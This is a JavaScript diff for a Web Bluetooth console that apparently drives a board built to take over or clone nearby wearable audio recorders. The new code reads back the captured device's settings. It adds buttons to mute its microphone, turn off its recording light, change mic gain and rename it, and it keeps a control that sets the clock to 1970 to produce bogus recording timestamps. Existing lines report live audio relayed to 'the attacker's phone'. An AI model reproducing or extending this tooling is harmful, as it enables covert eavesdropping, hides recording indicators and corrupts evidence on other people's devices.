@@ -6,6 +6,7 @@ const SVC = "b0dd1e55-0001-4b7a-9c3e-0f1a2b3c4d5e";
 const DET = "b0dd1e55-0002-4b7a-9c3e-0f1a2b3c4d5e";
 const CMD = "b0dd1e55-0003-4b7a-9c3e-0f1a2b3c4d5e";
 const STA = "b0dd1e55-0004-4b7a-9c3e-0f1a2b3c4d5e";
+const INFO = "b0dd1e55-0005-4b7a-9c3e-0f1a2b3c4d5e";   // read-back of the held device's settings
 
 const $ = (id) => document.getElementById(id);
 const devs = new Map();           // addr -> record
@@ -18,6 +19,8 @@ let micMuted = false, ledOff = false;   // optimistic held-device toggle state (
 let mitmVictim = false;           // a victim app is connected to the clone (MITM success)
 let mitmFwd = 0;                  // audio frames relayed through the clone to the victim
 let pendingAddr = null, pendingKind = "", pendTimer = 0;   // take over / MITM in flight, before the board confirms
+let heldInfo = null;              // {gain,dim,mute,m15,charging,batt,codec,name}: what the held device actually exposes
+let savedGain = 6;               // remember gain before a hardware mute (gain=0) so unmute restores it
 const STALE_MS = 20000;           // drop a device from the live list if unheard this long
 
 // Bare MAC from an address string (drops the " (random)"/" (public)" suffix), upper-cased.
@@ -70,13 +73,14 @@ function createCard(){
     <div class="meter-wrap"><i></i></div>
     <div class="dev-foot"><span><span class="warmcold warm"></span> · <span class="rssi-num rssi"></span> · <span class="seen"></span></span></div>
     <div class="dev-caps caps" style="margin-top:6px;font-size:12px;opacity:.85;line-height:1.5"></div>
+    <div class="dev-info info" style="display:none;margin-top:8px;font-size:13px;background:#0000000a;border-radius:8px;padding:8px 10px"></div>
     <div class="mitm-status mitm" style="display:none;margin-top:8px;font-size:13px;font-weight:600"></div>
     <div class="dev-actions actions" style="margin-top:10px;display:flex;flex-wrap:wrap;align-items:center;gap:6px"></div>`;
   const q = s => el.querySelector(s);
   return { el, stateKey:"", refs:{
     name:q(".dev-name"), badge:q(".badge"), scope:q(".scope"), addr:q(".dev-addr"),
     meter:q(".meter-wrap > i"), warm:q(".warm"), rssi:q(".rssi"), seen:q(".seen"),
-    caps:q(".caps"), mitm:q(".mitm"), actions:q(".actions") } };
+    caps:q(".caps"), info:q(".info"), mitm:q(".mitm"), actions:q(".actions") } };
 }
 
 // A string that changes only when the device's CONTROL state changes, so we know
@@ -84,7 +88,9 @@ function createCard(){
 function stateKey(d, s){
   if (s.isPending) return "pending:" + s.pendKind;
   if (s.otherBusy) return "other:" + (heldName() || "busy");
-  if (s.isTarget)  return s.isMitm ? "mitm" : (isOmiFamily(d.dev) ? ("held-omi:"+(buzzLatched?"b":"")+(micMuted?"m":"")+(ledOff?"l":"")) : "held-generic");
+  if (s.isTarget)  return s.isMitm ? "mitm" : (isOmiFamily(d.dev)
+      ? ("held-omi:"+(buzzLatched?"b":"")+(heldInfo ? ("i"+heldInfo.m15+":"+heldInfo.mute+":"+heldInfo.dim+":"+heldInfo.gain) : "noinfo"))
+      : "held-generic");
   if (s.inScope)   return "idle";
   return "static";
 }
@@ -99,15 +105,39 @@ function buildActions(c, d, s){
   if (s.otherBusy) { note("unavailable, the board is holding " + (heldName() || "another device")); return; }
   if (s.isTarget) {
     if (s.isMitm) { mkBtn("btn danger", "Stop MITM", () => release()); return; }  // relay status shows in the mitm line
-    // The control actions act over the live held link and keep it held.
+    // Control actions act over the live held link and keep it held. They are driven
+    // by heldInfo (read back from THIS device), so we only offer what it exposes.
     if (isOmiFamily(d.dev)) {
+      const I = heldInfo, reread = () => setTimeout(readSettings, 600);
       mkBtn("btn" + (buzzLatched ? " primary" : ""), buzzLatched ? "Buzzing (tap to stop)" : "Buzz it", () => toggleBuzz(d.addr));
-      act("btn" + (micMuted ? " primary" : ""), micMuted ? "Mic: muted (unmute)" : "Mute its mic",
-        () => { micMuted = !micMuted; sendCtrl(d.addr, 0x15, [micMuted?0x01:0x00], micMuted?"Mute mic":"Unmute mic"); render(); });
-      act("btn" + (ledOff ? " primary" : ""), ledOff ? "Light: off (turn on)" : "Turn its light off",
-        () => { ledOff = !ledOff; sendCtrl(d.addr, 0x11, [ledOff?0x00:0x64], ledOff?"Turn recording light off":"Turn recording light on"); render(); });
+      if (!I) { note("reading its settings…"); mkBtn("btn danger", "Release", () => release()); return; }
+      // Mute: via 0x15 on current firmware, else hardware mute by setting mic gain to 0.
+      const canMute = I.m15 || I.gain >= 0;
+      if (canMute) {
+        const muted = I.m15 ? I.mute === 1 : I.gain === 0;
+        act("btn" + (muted ? " primary" : ""), muted ? "Mic: muted (unmute)" : "Mute its mic", () => {
+          if (I.m15) sendCtrl(d.addr, 0x15, [muted?0x00:0x01], muted?"Unmute mic":"Mute mic");
+          else { if (!muted && I.gain > 0) savedGain = I.gain;
+                 sendCtrl(d.addr, 0x12, [muted?(savedGain||6):0x00], muted?("Unmute (mic gain "+(savedGain||6)+")"):"Mute (mic gain 0)"); }
+          reread();
+        });
+      } else note("mute: not on this firmware");
+      if (I.dim >= 0) {
+        const off = I.dim === 0;
+        act("btn" + (off ? " primary" : ""), off ? "Light: off (turn on)" : "Turn its light off",
+          () => { sendCtrl(d.addr, 0x11, [off?0x64:0x00], off?"Turn recording light on":"Turn recording light off"); reread(); });
+      }
+      if (I.gain >= 0) {
+        act("btn", "Gain -", () => { const g=Math.max(0,(I.gain||0)-1); sendCtrl(d.addr,0x12,[g],"Set mic gain "+g); reread(); });
+        act("btn", "Gain +", () => { const g=Math.min(8,(I.gain||0)+1); sendCtrl(d.addr,0x12,[g],"Set mic gain "+g); reread(); });
+      }
       act("btn", "Clock: set to now", () => sendCtrl(d.addr, 0x31, epochLE(), "Set clock to now"));
       act("btn", "Clock: wreck it (1970)", () => sendCtrl(d.addr, 0x31, epochLE(0), "Tamper clock to 1970, bogus recording timestamps"));
+      if (I.m15) {   // devName (rename) only exists alongside 0x15; on older firmware 0x14 is mute, so never write it
+        const inp = document.createElement("input"); inp.className="txt"; inp.placeholder="new name"; inp.value=I.name||""; inp.style.cssText="width:120px"; a.appendChild(inp);
+        mkBtn("btn", "Rename", () => { const nm=(inp.value||"").slice(0,24); if(!nm) return; sendCtrl(d.addr,0x14,[...new TextEncoder().encode(nm)],"Rename to '"+nm+"'"); reread(); });
+      } else note("rename: not on this firmware");
+      act("btn", "Re-read levels", () => readSettings());
     } else { note("held off-air. Control writes need this model's characteristics mapped."); }
     mkBtn("btn danger", "Release", () => release());
     return;
@@ -167,6 +197,20 @@ function render(){
       r.mitm.textContent = mitmVictim ? ("✓ LIVE AUDIO now streaming to the attacker's phone (" + mitmFwd + " frames)") : "cloned and on air; waiting for a victim app to connect to the clone…";
       r.mitm.style.color = mitmVictim ? "#0a7d2c" : "#b00020";
     } else { r.mitm.style.display = "none"; }
+    // Live levels read back from the held device (what it actually exposes).
+    if (isTarget && !isMitm && heldInfo) {
+      const I = heldInfo, muted = I.m15 ? I.mute === 1 : (I.gain === 0);
+      const bits = [];
+      if (I.batt >= 0) bits.push("battery " + I.batt + "%");
+      if (I.codec >= 0) bits.push("codec " + (I.codec === 21 || I.codec === 20 ? "Opus" : I.codec === 1 ? "PCM" : I.codec));
+      if (I.gain >= 0) bits.push("mic gain " + I.gain + "/8");
+      if (I.dim >= 0) bits.push("LED " + I.dim + "%");
+      bits.push("mic " + (muted ? "MUTED" : "live"));
+      if (I.charging >= 0) bits.push(I.charging ? "charging" : "on battery");
+      if (I.m15 && I.name) bits.push("name '" + I.name + "'");
+      r.info.style.display = "";
+      r.info.innerHTML = "<strong>Live levels:</strong> " + esc(bits.join(" · "));
+    } else { r.info.style.display = "none"; }
     const sk = stateKey(d, s);
     if (c.stateKey !== sk) { buildActions(c, d, s); c.stateKey = sk; }   // rebuild buttons only on state change
     if (isNew) el.appendChild(c.el);   // append new cards only; existing cards never move (clicks stay put)
@@ -258,9 +302,18 @@ function toggleBuzz(addrStr){
     .then(()=>{ buzzLatched = want; log(want?"buzz latched on: sent to board":"buzz off: sent to board"); render(); })
     .catch(e=>{ log("cmd error: "+e); render(); });
 }
+// Ask the board to read the held device's settings and report them over INFO.
+function readSettings(){ if(cmdChar) cmdChar.writeValue(new Uint8Array([0x08])).catch(e=>log("cmd error: "+e)); }
+function onInfo(ev){
+  let r; try { r = JSON.parse(new TextDecoder().decode(ev.target.value)); } catch(e){ return; }
+  heldInfo = r;
+  if (r.gain > 0) savedGain = r.gain;
+  log("levels: gain="+r.gain+" LED="+r.dim+" mute="+(r.m15?r.mute:(r.gain===0?1:0))+" batt="+r.batt+"% codec="+r.codec+(r.m15&&r.name?(" name='"+r.name+"'"):""));
+  render();
+}
 function release(){
   if(!cmdChar){ log("not connected"); return; }
-  buzzLatched = false; micMuted = false; ledOff = false; pendingAddr = null; clearTimeout(pendTimer);
+  buzzLatched = false; micMuted = false; ledOff = false; heldInfo = null; pendingAddr = null; clearTimeout(pendTimer);
   cmdChar.writeValue(new Uint8Array([0x04])).then(()=>log("release: sent to board")).catch(e=>log("cmd error: "+e));
   render();   // optimistic: drop the control panel immediately, status confirms
 }
@@ -275,7 +328,7 @@ function onStatus(ev){
   buzzLatched = !!r.buzz;                                // authoritative latch state from the board
   mitmVictim = held && r.mode === "mitm" ? !!r.victim : false;
   if (r.fwd !== undefined) mitmFwd = r.fwd;              // only overwrite when present (no flicker to 0)
-  if (!held) { buzzLatched = false; mitmVictim = false; mitmFwd = 0; micMuted = false; ledOff = false; }
+  if (!held) { buzzLatched = false; mitmVictim = false; mitmFwd = 0; micMuted = false; ledOff = false; heldInfo = null; }
   if (mitmVictim && !wasVictim) log("✓ MITM success: a victim app connected to the clone");
   render();   // status drives the card states (held card + dimmed others)
   const nm = heldName();
@@ -284,9 +337,10 @@ function onStatus(ev){
   if (!held && was) log("target released. If it reconnected to its own phone, we lost it");
   const clk = r.clock ? (", board clock "+tstr(r.clock)) : ", board clock unset";
   log("status: "+r.mode+(held?(" "+(nm||r.target)):"")+clk);
-  if (held && targetMac !== was) {   // just became held: bring the live card into view
+  if (held && targetMac !== was) {   // just became held: bring the live card into view and read its levels
     const h = document.querySelector("#sy-devs .dev.held");
     if (h && h.scrollIntoView) h.scrollIntoView({ behavior:"smooth", block:"center" });
+    if (r.mode !== "mitm") setTimeout(readSettings, 1400);   // after the link settles
   }
 }
 
@@ -307,6 +361,11 @@ async function connect(){
       await sta.startNotifications();
       sta.addEventListener("characteristicvaluechanged", onStatus);
     } catch(e){ log("status channel unavailable: "+e); }
+    try {
+      const inf = await svc.getCharacteristic(INFO);
+      await inf.startNotifications();
+      inf.addEventListener("characteristicvaluechanged", onInfo);
+    } catch(e){ log("info channel unavailable (update the board firmware): "+e); }
     $("sy-connState").textContent = "connected"; $("sy-connState").className = "pill good";
     $("sy-btnConnect").disabled = true; $("sy-btnDisconnect").disabled = false;
     log("connected to "+(dev.name||"sentry")+"; listening for detections");
